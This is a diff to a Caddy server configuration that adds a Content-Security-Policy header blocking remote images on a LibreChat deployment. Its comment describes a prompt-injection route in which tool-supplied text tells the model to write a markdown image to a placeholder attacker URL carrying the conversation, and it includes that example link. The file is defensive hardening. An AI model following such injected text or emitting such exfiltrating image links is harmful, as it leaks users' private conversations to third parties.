@@ -167,6 +167,21 @@
     respond `{"error": "This service is restarting.  Try again in a minute.", "retry_after": 30}` 503
 }
 
+# No image from anywhere but the chat's own host.  LibreChat renders any
+# remote image a model writes in markdown, so text a tool brings into a turn
+# (an abstract, a search result, a file) can tell the model to write
+# ![](https://attacker/?q=<the conversation>), and the browser sends it the
+# moment the answer draws.  LibreChat's own CSP can't close it: it is opt-in,
+# report-only by default, and allows `https:` images on 0.8.8 and 0.8.9 alike
+# (CSP_IMG_SRC_EXTRA only adds).  img-src alone, so nothing else the app
+# loads is touched; a CSP LibreChat sends as well is enforced beside this
+# one, never instead of it.  Imported by the chat host and every rendered
+# course vhost; `just egress-check` reads it back off each (Layer 8).
+# docs/design-walls.md, "An image that carries the chat out".
+(no_remote_images) {
+    header Content-Security-Policy "img-src 'self' data: blob:"
+}
+
 # The chat — where everyone lives
 #
 # X-Tenant-Id is stripped because our LibreChat pin TRUSTS it: on /oauth and
@@ -182,6 +197,7 @@
     # handler below rather than replacing it.
     import upgrade_page
     import upgrade_flag
+    import no_remote_images
 
     # This box's own rules for its chat host: site/caddy/chat/*.caddy, which
     # a box's site/compose.yml mounts on the edge at /etc/caddy-site.  With no
